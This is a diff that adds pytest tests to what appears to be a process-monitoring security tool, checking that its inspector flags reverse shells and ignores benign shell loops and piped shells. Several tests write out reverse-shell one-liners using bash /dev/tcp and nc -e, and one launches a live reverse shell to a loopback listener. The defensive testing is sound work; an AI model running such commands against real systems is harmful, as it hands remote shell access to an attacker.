@@ -386,3 +386,93 @@ def test_double_click_on_the_menu_entry_is_off_then_on(
     for click in clicks:
         click.join(timeout=10)
     assert order == ["off", "on"] and state["active"]
+
+
+# ---------------- reverse shells, however they are wrapped ----------------
+@pytest.mark.parametrize("payload", [
+    "while :; do bash -i >& /dev/tcp/127.0.0.1/4444 0>&1; sleep 1; done",
+    "for i in 1 2; do nc 10.0.0.1 4444 -e /bin/sh; done",
+    "if true; then bash -i >& /dev/tcp/10.0.0.1/9 0>&1; fi",
+])
+def test_reverse_shell_wrapped_in_shell_syntax_is_runtime_evidence(payload: str) -> None:
+    from aegisx_api.detection.defaults import create_default_engine
+    from aegisx_api.protect.procscan import ProcessInspector, ProcInfo
+
+    inspector = ProcessInspector(create_default_engine())
+    info = ProcInfo(1, 1, 1000, 1, "/usr/bin/bash", ["bash", "-c", payload], "/")
+    verdict = inspector.inspect(info)
+    assert verdict.runtime_score >= 90  # auto-pause, not just "ask"
+
+
+def test_benign_shell_loop_stays_quiet() -> None:
+    from aegisx_api.detection.defaults import create_default_engine
+    from aegisx_api.protect.procscan import ProcessInspector, ProcInfo
+
+    inspector = ProcessInspector(create_default_engine())
+    argv = ["bash", "-c", "while :; do echo hi; sleep 1; done"]
+    assert inspector.inspect(ProcInfo(1, 1, 1000, 1, "/usr/bin/bash", argv, "/")).findings == []
+
+
+def test_shell_driven_over_a_network_socket_is_caught_whatever_its_command_line() -> None:
+    """A reverse shell launched from a script has a plain `bash -i` command line: the
+    only evidence is that its stdin/stdout are a TCP connection."""
+    import socket
+
+    from aegisx_api.protect.procscan import read_proc, stdio_socket_findings
+
+    server = socket.create_server(("127.0.0.1", 0))
+    port = server.getsockname()[1]
+    proc = subprocess.Popen(  # noqa: S603 - connects only to our own loopback listener
+        ["/bin/bash", "-c", f"exec 3<>/dev/tcp/127.0.0.1/{port}; exec bash -i <&3 >&3 2>&3"],
+        stdin=subprocess.DEVNULL, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
+        start_new_session=True,
+    )
+    try:
+        conn, _ = server.accept()
+        deadline = time.monotonic() + 5
+        found: list[object] = []
+        while not found and time.monotonic() < deadline:
+            info = read_proc(proc.pid)
+            found = stdio_socket_findings(info) if info else []
+            time.sleep(0.05)
+        assert found and found[0].rule_id == "PROC_SHELL_STDIO_SOCKET"  # type: ignore[attr-defined]
+        conn.close()
+    finally:
+        os.killpg(proc.pid, signal.SIGKILL)
+        proc.wait()
+        server.close()
+
+
+def test_terminal_and_pipe_shells_are_not_network_shells() -> None:
+    from aegisx_api.protect.procscan import read_proc, stdio_socket_findings
+
+    proc = subprocess.Popen(["/bin/bash", "-c", "sleep 5"], stdin=subprocess.PIPE,
+                            stdout=subprocess.PIPE, start_new_session=True)
+    try:
+        time.sleep(0.2)
+        info = read_proc(proc.pid)
+        assert info is not None and stdio_socket_findings(info) == []
+    finally:
+        proc.kill()
+        proc.wait()
+
+
+def test_question_about_an_exited_program_is_withdrawn(tmp_path: Path) -> None:
+    marker = tmp_path / "withdrawn"
+    fake = _fake_tool(tmp_path, "notify-send",
+                      f"trap '/usr/bin/touch {marker}; exit 0' INT\necho 5\n"
+                      "while :; do /usr/bin/sleep 0.05; done\n")
+    popups = Popups(enabled=False)
+    popups.notify_send = str(fake)
+    gone = {"kind": "frozen", "pid": 999999, "start_ticks": 1}
+    alive = {"kind": "held", "id": "x"}
+    popups.show("t", "b", actions={"kill": "x"}, context=gone)
+    deadline = time.monotonic() + 5
+    while not popups.open and time.monotonic() < deadline:
+        time.sleep(0.02)
+    assert popups.withdraw_where(lambda ctx: False) == 0
+    assert popups.withdraw_where(Guardian._process_gone) == 1
+    deadline = time.monotonic() + 5
+    while not marker.exists() and time.monotonic() < deadline:
+        time.sleep(0.02)
+    assert marker.exists() and not Guardian._process_gone(alive)
